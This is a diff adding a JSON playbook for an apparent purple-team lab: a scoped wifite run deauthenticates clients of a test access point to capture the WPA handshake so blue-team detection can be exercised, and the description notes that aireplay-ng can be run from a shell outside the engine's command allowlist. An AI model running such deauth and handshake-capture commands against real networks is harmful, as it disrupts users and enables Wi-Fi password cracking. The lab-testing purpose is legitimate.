@@ -1,0 +1,24 @@
+{
+  "id": "cell1-nopmf-deauth",
+  "name": "Cell 1 - NoPMF 2.4 deauth (purple-loop)",
+  "description": "LAB ONLY. Targets Example_NoPMF (PMF off) with wifite, which deauths associated clients to capture the WPA handshake - those deauths are what Blue/Heimdallr traces, and the forced rejoin also exercises handshake detection. aireplay-ng is NOT on the engine command allowlist, so this uses wifite (which is). For a clean, countable 5-frame deauth instead, run aireplay-ng from Red's shell (Web Terminal/SSH), where the allowlist does not apply. iface/bssid/channel come from the wireless run form. Verify keys against a built-in playbook.",
+  "wireless": true,
+  "steps": [
+    {
+      "name": "Scoped wifite run (deauths target, captures handshake)",
+      "phase": "assessment",
+      "action": "command",
+      "active": true,
+      "params": {
+        "tool": "wifite",
+        "args": ["-i", "{iface}", "--bssid", "{bssid}", "-c", "{channel}", "--wpa", "--no-wps", "--kill"],
+        "timeout": 300
+      }
+    },
+    {
+      "name": "Report",
+      "phase": "reporting",
+      "action": "report"
+    }
+  ]
+}
